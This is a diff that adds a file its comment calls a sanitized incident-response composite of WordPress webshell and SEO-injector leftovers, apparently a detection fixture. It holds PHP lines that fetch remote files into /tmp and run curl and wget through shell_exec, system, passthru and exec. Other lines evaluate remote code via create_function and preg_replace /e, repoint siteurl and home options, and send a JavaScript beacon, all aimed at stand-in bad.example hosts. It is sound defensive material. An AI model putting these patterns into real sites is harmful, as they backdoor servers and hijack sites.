@@ -1,0 +1,28 @@
+<!DOCTYPE html>
+<html><body>
+<!-- Sanitized IR composite: WP SEO / webshell leftovers (no live payload) -->
+<?php
+// remote dropper-style leftovers
+file_put_contents("/tmp/x", file_get_contents("https://php-put.bad.example/drop.php"));
+copy("https://php-copy.bad.example/c.bin", "/tmp/c.bin");
+wp_remote_get("https://php-wprg.bad.example/g");
+wp_remote_post("https://php-wprp.bad.example/p", array());
+wp_safe_remote_get("https://php-wpsafe.bad.example/s");
+// command-channel style (URL only; no exploit body)
+shell_exec("curl -s https://php-shell.bad.example/s.sh");
+system("wget -q https://php-sys.bad.example/w");
+passthru("curl https://php-pass.bad.example/p");
+exec("curl https://php-exec.bad.example/e");
+// legacy create_function / preg_replace /e dump
+create_function("", "return file_get_contents(\"https://php-cfunc.bad.example/f\");");
+preg_replace("/.*/e", "file_get_contents(\"https://php-prege.bad.example/r\")", "");
+// option-table SEO injector leftovers
+update_option("siteurl", "https://php-opt.bad.example/");
+add_option("home", "https://php-addopt.bad.example/");
+?>
+<script>
+// companion beacon
+fetch("https://php-fetch.bad.example/b");
+</script>
+<a href="https://visible.example.com/ok">ok</a>
+</body></html>
